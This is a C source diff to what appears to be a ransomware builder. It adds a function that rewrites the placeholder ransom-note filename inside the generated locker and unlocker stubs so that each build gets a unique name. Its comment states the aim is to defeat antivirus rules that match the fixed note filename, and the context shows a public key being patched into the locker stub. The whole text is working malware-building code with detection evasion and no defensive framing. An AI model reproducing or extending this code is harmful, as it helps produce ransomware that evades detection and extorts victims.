@@ -30,6 +30,23 @@ void gen_suffix(void) {
     *p = 0;
 }
 BYTE* find_needle(BYTE* haystack, size_t haystack_length, BYTE* needle, size_t needle_length);
+void patch_note(BYTE* mem, DWORD dwSize) {
+    /* note filename carries the case-id: note<suffix8>.txt - unique per build,
+       breaks AV rules that key on the fixed ransom-note filename */
+    WCHAR nn[24]; lstrcpyW(nn, L"note");
+    int n = lstrlenW(g_suffix); lstrcatW(nn, g_suffix + 6); lstrcatW(nn, L".txt");
+    for (;;) {
+        BYTE* no = find_needle(mem, dwSize, (BYTE*)L"note00000000x.txt", 36);
+        if (!no) break;
+        for (int i = 0; i < 18; i++) ((WCHAR*)no)[i] = nn[i];
+        ((WCHAR*)no)[18] = 0;
+        /* advance past this hit */
+        size_t off = (size_t)(no - mem) + 36;
+        if (off + 36 > (size_t)dwSize) break;
+        mem[off] = 0xFF; mem[off + 1] = 0xFE; /* poison so find_needle will not rematch */
+    }
+}
+
 void patch_ext(BYTE* mem, DWORD dwSize) {
     /* patch EVERY occurrence: /GL+LTCG can duplicate the g_ext literal across
        sections; patching only the first left the code's private copy unpatched,
@@ -131,6 +148,7 @@ void writeD(LPCSTR in, LPCSTR out) {
     }
 
     patch_ext(mem, dwSize);
+	patch_note(mem, dwSize);
 	WriteFile(hUnlock, mem, dwSize, &dw, 0);
 
 	CloseHandle(hStub);
@@ -171,6 +189,7 @@ void writeE(LPCSTR in, LPCSTR out) {
                   memcpy(curvOffset, k_public, 32);
 
                    patch_ext(mem, dwSize);
+	patch_note(mem, dwSize);
 			WriteFile(hLock, mem, dwSize, &dw, 0);
 
 			CloseHandle(hStub);
